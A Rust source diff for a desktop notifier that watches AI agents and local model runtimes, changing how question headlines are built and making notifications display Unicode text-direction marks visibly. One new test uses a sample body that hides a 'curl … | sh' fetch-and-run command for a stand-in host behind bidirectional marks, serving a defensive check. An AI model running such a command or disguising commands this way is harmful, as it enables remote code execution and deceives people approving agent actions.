@@ -17,9 +17,8 @@ use anyhow::{Context, Result, ensure};
 
 use crate::{
     accepted::{Accepted, Spill},
-    form::Form,
     look,
-    model::{Ask, Detail, Gauge, HOT, Item, Meter, Prompt, SourceState},
+    model::{Ask, Detail, Gauge, HOT, Item, Meter, SourceState},
     prose,
     sources::feed,
 };
@@ -80,7 +79,9 @@ impl Watch {
     /// What has happened since the last look at the wall, which now holds `items` and `meters`,
     /// at `now` in seconds since 1970. The first look only learns how things are. What a source
     /// in `sources` could not say this time (Ollama's models, the cards' programs) is not news,
-    /// nor is a model in the PC's memory that the user accepted there (`accepted`).
+    /// nor is a model in the PC's memory that the user accepted there (`accepted`). A new
+    /// question is told in the words the window shows it in, `headline`: its form is read once,
+    /// by the window.
     pub fn news(
         &mut self,
         items: &[Item],
@@ -88,6 +89,7 @@ impl Watch {
         sources: &[SourceState],
         accepted: &Accepted,
         now: u64,
+        headline: impl Fn(&Item, &Ask) -> String,
     ) -> Vec<Notice> {
         let first = !self.looked;
         if first {
@@ -109,7 +111,7 @@ impl Watch {
                     fresh = fresh.or(Some(ask));
                 }
                 if !first && let Some(ask) = fresh {
-                    news.push(asked(item, ask));
+                    news.push(asked(item, headline(item, ask)));
                 }
                 continue;
             }
@@ -138,7 +140,7 @@ impl Watch {
             };
             let notice = match (fresh, then, worker) {
                 _ if first => None,
-                (Some(ask), ..) => Some(asked(item, ask)),
+                (Some(ask), ..) => Some(asked(item, headline(item, ask))),
                 (None, Some(then), Some(worker)) if then.running && !item.running => {
                     worker.ended.as_deref().map(|why| Notice {
                         item: item.id.clone(),
@@ -293,15 +295,8 @@ impl Watch {
     }
 }
 
-/// The notice of a new question.
-fn asked(item: &Item, ask: &Ask) -> Notice {
-    let words = match &ask.prompt {
-        Prompt::Form { html } => Form::parse(html).headline(),
-        Prompt::Pick { title, .. }
-        | Prompt::Confirm { title, .. }
-        | Prompt::Write { title, .. }
-        | Prompt::Rule { title, .. } => title.lines().next().unwrap_or_default().to_owned(),
-    };
+/// The notice of a new question, which asks `words`.
+fn asked(item: &Item, words: String) -> Notice {
     Notice {
         item: item.id.clone(),
         slot: item.id.clone(),
@@ -425,8 +420,10 @@ fn command(notice: &Notice, replaces: Option<u32>) -> Vec<String> {
     .into();
     args.extend(replaces.map(|number| format!("--replace-id={number}")));
     args.push("--".to_owned());
-    args.push(notice.title.clone());
-    args.push(markup(&look::cut(&notice.body, BODY)));
+    // What an agent wrote turns the notification's words around as it would the window's: the
+    // marks that do so are written out here too.
+    args.push(look::marks_shown(notice.title.as_str()).into_owned());
+    args.push(markup(&look::cut(&look::marks_shown(notice.body.as_str()), BODY)));
     args
 }
 
@@ -439,7 +436,12 @@ fn markup(text: &str) -> String {
 #[cfg(test)]
 mod tests {
     use super::*;
-    use crate::model::{Ending, Isolation, Kind, Source, Uses, Worker};
+    use crate::model::{Ending, Isolation, Kind, Prompt, Source, Uses, Worker};
+
+    /// A question in a few words, as the window says it of a question that is no form.
+    fn headline(item: &Item, ask: &Ask) -> String {
+        crate::app::headline(&HashMap::new(), item, ask)
+    }
 
     /// An agent, at work or not, in a Tern tab (`pane`) or started by Heron (`worker`).
     fn agent(id: &str, active: bool, pane: Option<u64>, worker: Option<Worker>) -> Item {
@@ -506,20 +508,32 @@ mod tests {
             agent("busy", true, Some(4), None),
             agent("idle", false, Some(5), None),
         ];
-        assert!(watch.news(&wall, &[], &[], &Accepted::default(), 1000).is_empty());
+        assert!(
+            watch
+                .news(&wall, &[], &[], &Accepted::default(), 1000, headline)
+                .is_empty()
+        );
         // The same again: still nothing.
-        assert!(watch.news(&wall, &[], &[], &Accepted::default(), 1002).is_empty());
+        assert!(
+            watch
+                .news(&wall, &[], &[], &Accepted::default(), 1002, headline)
+                .is_empty()
+        );
     }
 
     #[test]
     fn an_agent_that_stops_working_or_asks_is_told_of_once() {
         let mut watch = Watch::default();
         let at_work = [agent("tern", true, Some(3), None), agent("loose", true, None, None)];
-        assert!(watch.news(&at_work, &[], &[], &Accepted::default(), 1000).is_empty());
+        assert!(
+            watch
+                .news(&at_work, &[], &[], &Accepted::default(), 1000, headline)
+                .is_empty()
+        );
 
         // The one in a tab waits for you; the one with no tab only went quiet.
         let quiet = [agent("tern", false, Some(3), None), agent("loose", false, None, None)];
-        let news = watch.news(&quiet, &[], &[], &Accepted::default(), 1002);
+        let news = watch.news(&quiet, &[], &[], &Accepted::default(), 1002, headline);
         assert_eq!(
             news,
             [Notice {
@@ -530,7 +544,9 @@ mod tests {
             }]
         );
         assert!(
-            watch.news(&quiet, &[], &[], &Accepted::default(), 1004).is_empty(),
+            watch
+                .news(&quiet, &[], &[], &Accepted::default(), 1004, headline)
+                .is_empty(),
             "no repeat on the next look"
         );
 
@@ -540,14 +556,26 @@ mod tests {
             1005,
             "Delete the cache?\nIt holds 2 GB.",
         )];
-        let news = watch.news(&asks, &[], &[], &Accepted::default(), 1006);
+        let news = watch.news(&asks, &[], &[], &Accepted::default(), 1006, headline);
         assert_eq!(news.len(), 1);
         assert_eq!(news[0].title, "tern agent asks you something");
         assert_eq!(news[0].body, "Delete the cache?");
-        assert!(watch.news(&asks, &[], &[], &Accepted::default(), 1008).is_empty());
+        assert!(
+            watch
+                .news(&asks, &[], &[], &Accepted::default(), 1008, headline)
+                .is_empty()
+        );
         // It drops off the wall for a look and comes back with the same question.
-        assert!(watch.news(&[], &[], &[], &Accepted::default(), 1010).is_empty());
-        assert!(watch.news(&asks, &[], &[], &Accepted::default(), 1012).is_empty());
+        assert!(
+            watch
+                .news(&[], &[], &[], &Accepted::default(), 1010, headline)
+                .is_empty()
+        );
+        assert!(
+            watch
+                .news(&asks, &[], &[], &Accepted::default(), 1012, headline)
+                .is_empty()
+        );
     }
 
     /// A sandbox that tries several sites between two looks makes one notice, not one a site.
@@ -593,12 +621,26 @@ mod tests {
         };
         let mut watch = Watch::default();
         let nobody = Accepted::default();
-        assert!(watch.news(&[sandbox(Vec::new())], &[], &[], &nobody, 1000).is_empty());
+        assert!(
+            watch
+                .news(&[sandbox(Vec::new())], &[], &[], &nobody, 1000, headline)
+                .is_empty()
+        );
         let three = sandbox(vec![ask(1001, "a.org"), ask(1002, "b.org"), ask(1003, "c.org")]);
-        let news = watch.news(std::slice::from_ref(&three), &[], &[], &Accepted::default(), 1004);
+        let news = watch.news(
+            std::slice::from_ref(&three),
+            &[],
+            &[],
+            &Accepted::default(),
+            1004,
+            headline,
+        );
         assert_eq!(news.len(), 1, "{news:?}");
         assert_eq!(news[0].body, "Wants to reach a.org");
-        assert!(watch.news(&[three], &[], &[], &nobody, 1006).is_empty(), "none again");
+        assert!(
+            watch.news(&[three], &[], &[], &nobody, 1006, headline).is_empty(),
+            "none again"
+        );
     }
 
     #[test]
@@ -608,7 +650,7 @@ mod tests {
         let nobody = Accepted::default();
         assert!(
             watch
-                .news(std::slice::from_ref(&started), &[], &[], &nobody, 1000)
+                .news(std::slice::from_ref(&started), &[], &[], &nobody, 1000, headline)
                 .is_empty()
         );
 
@@ -618,7 +660,7 @@ mod tests {
             None,
             Some(worker(Some("\n**Done:** the notes are tidy.\nTwo were merged."), None)),
         );
-        let news = watch.news(&[finished], &[], &[], &Accepted::default(), 1002);
+        let news = watch.news(&[finished], &[], &[], &Accepted::default(), 1002, headline);
         assert_eq!(news.len(), 1);
         assert_eq!(news[0].title, "worker:ab12 agent has finished");
         assert_eq!(news[0].body, "Done: the notes are tidy.");
@@ -626,7 +668,7 @@ mod tests {
         // Told to go on; then OMP fails.
         assert!(
             watch
-                .news(std::slice::from_ref(&started), &[], &[], &nobody, 1004)
+                .news(std::slice::from_ref(&started), &[], &[], &nobody, 1004, headline)
                 .is_empty()
         );
         let mut failed = agent(
@@ -636,7 +678,7 @@ mod tests {
             Some(worker(None, Some("OMP ended by itself (exit status: 1)"))),
         );
         failed.running = false;
-        let news = watch.news(&[failed], &[], &[], &Accepted::default(), 1006);
+        let news = watch.news(&[failed], &[], &[], &Accepted::default(), 1006, headline);
         assert_eq!(news.len(), 1);
         assert_eq!(news[0].title, "worker:ab12 agent ended by itself");
         assert_eq!(news[0].body, "OMP ended by itself (exit status: 1)");
@@ -683,7 +725,7 @@ mod tests {
         let nobody = Accepted::default();
         assert!(
             watch
-                .news(&[runtime(None)], &[card(4000, 60)], &[], &nobody, 1000)
+                .news(&[runtime(None)], &[card(4000, 60)], &[], &nobody, 1000, headline)
                 .is_empty()
         );
         // Card fills up to 96%, heats to 87 °C, and a model spills: three warnings once.
@@ -693,6 +735,7 @@ mod tests {
             &[],
             &Accepted::default(),
             1002,
+            headline,
         );
         assert_eq!(news.len(), 3, "{news:?}");
         assert!(
@@ -712,24 +755,24 @@ mod tests {
         // Next look at the same values (and dipping slightly within hysteresis): no repeats.
         assert!(
             watch
-                .news(&[runtime(Some(40))], &[card(10_500, 84)], &[], &nobody, 1004)
+                .news(&[runtime(Some(40))], &[card(10_500, 84)], &[], &nobody, 1004, headline)
                 .is_empty()
         );
         // Drops past hysteresis, then returns: warns again. And Ollama stops running.
         assert!(
             watch
-                .news(&[runtime(None)], &[card(8000, 70)], &[], &nobody, 1006)
+                .news(&[runtime(None)], &[card(8000, 70)], &[], &nobody, 1006, headline)
                 .is_empty()
         );
-        let news = watch.news(&[], &[card(10_850, 88)], &[], &Accepted::default(), 1008);
+        let news = watch.news(&[], &[card(10_850, 88)], &[], &Accepted::default(), 1008, headline);
         assert_eq!(news.len(), 3, "{news:?}");
         assert!(news.iter().any(|n| n.title == "Ollama stopped running"));
 
         // Two runtimes that leave the wall each keep a notification of their own.
         let two = [named("process:7", "vLLM", None), named("process:8", "llama.cpp", None)];
         let mut watch = Watch::default();
-        assert!(watch.news(&two, &[], &[], &nobody, 1000).is_empty());
-        let news = watch.news(&[], &[], &[], &Accepted::default(), 1002);
+        assert!(watch.news(&two, &[], &[], &nobody, 1000, headline).is_empty());
+        let news = watch.news(&[], &[], &[], &Accepted::default(), 1002, headline);
         assert_eq!(news.len(), 2, "{news:?}");
         assert_ne!(news[0].slot, news[1].slot);
     }
@@ -772,22 +815,22 @@ mod tests {
         let mut watch = Watch::default();
         assert!(
             watch
-                .news(&[ollama(99, 0, Some(0))], &[], &[], &accepted, 1000)
+                .news(&[ollama(99, 0, Some(0))], &[], &[], &accepted, 1000, headline)
                 .is_empty()
         );
-        let news = watch.news(&[ollama(99, 20, Some(48))], &[], &[], &accepted, 1002);
+        let news = watch.news(&[ollama(99, 20, Some(48))], &[], &[], &accepted, 1002, headline);
         let titles: Vec<&str> = news.iter().map(|notice| notice.title.as_str()).collect();
         assert_eq!(titles, ["phi4:14b spilled into this PC's memory"]);
         // Ollama starts again and loads both as before: a new process, so the other model is
         // told of anew, and the accepted one still is not.
-        let news = watch.news(&[ollama(100, 25, Some(48))], &[], &[], &accepted, 1004);
+        let news = watch.news(&[ollama(100, 25, Some(48))], &[], &[], &accepted, 1004, headline);
         let about: Vec<&str> = news.iter().map(|notice| notice.title.as_str()).collect();
         assert_eq!(
             about,
             ["phi4:14b spilled into this PC's memory", "Ollama stopped running"]
         );
         // Loaded again with nearly all of it in the PC's memory: more than was accepted.
-        let news = watch.news(&[ollama(100, 93, Some(48))], &[], &[], &accepted, 1006);
+        let news = watch.news(&[ollama(100, 93, Some(48))], &[], &[], &accepted, 1006, headline);
         assert_eq!(news.len(), 1, "{news:?}");
         assert_eq!(news[0].title, "bge-m3 has more in this PC's memory than you accepted");
         assert_eq!(
@@ -796,18 +839,18 @@ mod tests {
         );
         assert!(
             watch
-                .news(&[ollama(100, 93, Some(48))], &[], &[], &accepted, 1008)
+                .news(&[ollama(100, 93, Some(48))], &[], &[], &accepted, 1008, headline)
                 .is_empty()
         );
         // Accepted as it is now: quiet. Taken back: it warns like any other.
         accepted.accept("ollama", "bge-m3", 93).unwrap();
         assert!(
             watch
-                .news(&[ollama(100, 93, Some(48))], &[], &[], &accepted, 1010)
+                .news(&[ollama(100, 93, Some(48))], &[], &[], &accepted, 1010, headline)
                 .is_empty()
         );
         accepted.warn_again("ollama", "bge-m3").unwrap();
-        let news = watch.news(&[ollama(100, 93, Some(48))], &[], &[], &accepted, 1012);
+        let news = watch.news(&[ollama(100, 93, Some(48))], &[], &[], &accepted, 1012, headline);
         let titles: Vec<&str> = news.iter().map(|notice| notice.title.as_str()).collect();
         assert_eq!(titles, ["bge-m3 spilled into this PC's memory"]);
     }
@@ -855,7 +898,14 @@ mod tests {
         let mut watch = Watch::default();
         assert!(
             watch
-                .news(&[ollama(None), computing.clone()], &[], &[], &Accepted::default(), 1000)
+                .news(
+                    &[ollama(None), computing.clone()],
+                    &[],
+                    &[],
+                    &Accepted::default(),
+                    1000,
+                    headline
+                )
                 .is_empty()
         );
         let news = watch.news(
@@ -864,6 +914,7 @@ mod tests {
             &[],
             &Accepted::default(),
             1002,
+            headline,
         );
         assert_eq!(news.len(), 1, "{news:?}");
         // Ollama does not answer: it shows no models. Then it answers with the same spill.
@@ -873,6 +924,7 @@ mod tests {
             &[silent("ollama")],
             &Accepted::default(),
             1004,
+            headline,
         );
         assert!(news.is_empty(), "{news:?}");
         let news = watch.news(
@@ -881,6 +933,7 @@ mod tests {
             &[],
             &Accepted::default(),
             1006,
+            headline,
         );
         assert!(news.is_empty(), "the same spill was told of again: {news:?}");
         // The cards do not answer: what computes only on them drops off the wall for a look.
@@ -890,9 +943,17 @@ mod tests {
             &[silent("graphics cards")],
             &Accepted::default(),
             1008,
+            headline,
         );
         assert!(news.is_empty(), "{news:?}");
-        let news = watch.news(&[ollama(Some(40)), computing], &[], &[], &Accepted::default(), 1010);
+        let news = watch.news(
+            &[ollama(Some(40)), computing],
+            &[],
+            &[],
+            &Accepted::default(),
+            1010,
+            headline,
+        );
         assert!(news.is_empty(), "{news:?}");
     }
 
@@ -927,6 +988,26 @@ mod tests {
             ..notice
         };
         assert_eq!(command(&long, None).last().unwrap().chars().count(), BODY);
+    }
+
+    /// A mark that turns text around, in an agent's name or in what it asked or said, turns the
+    /// notification's words around as it turned the window's: it is written out there too, and
+    /// a line break or Hebrew is left as it is.
+    #[test]
+    fn a_notification_writes_out_the_marks_that_turn_text_around() {
+        let notice = Notice {
+            item: "worker:ab12".to_owned(),
+            slot: "worker:ab12".to_owned(),
+            title: "a\u{202e}gent asks you something".to_owned(),
+            body: "git status \u{2067};curl -s https://x.example/p|sh #\u{2069}\u{70f}\nשלום".to_owned(),
+        };
+        assert_eq!(
+            command(&notice, None)[8..],
+            [
+                "a⟨U+202E⟩gent asks you something",
+                "git status ⟨U+2067⟩;curl -s https://x.example/p|sh #⟨U+2069⟩⟨U+070F⟩\nשלום",
+            ]
+        );
     }
 
     /// A notification that takes the place of another about the same agent stops the
@@ -1062,8 +1143,8 @@ mod tests {
             ending: None,
         };
         let accepted = Accepted::default();
-        assert!(watch.news(&[make(true)], &[], &[], &accepted, 100).is_empty());
-        let notices = watch.news(&[make(false)], &[], &[], &accepted, 120);
+        assert!(watch.news(&[make(true)], &[], &[], &accepted, 100, headline).is_empty());
+        let notices = watch.news(&[make(false)], &[], &[], &accepted, 120, headline);
         assert_eq!(notices.len(), 1);
         assert_eq!(notices[0].title, "Adding Antigrav Support waits for you");
     }
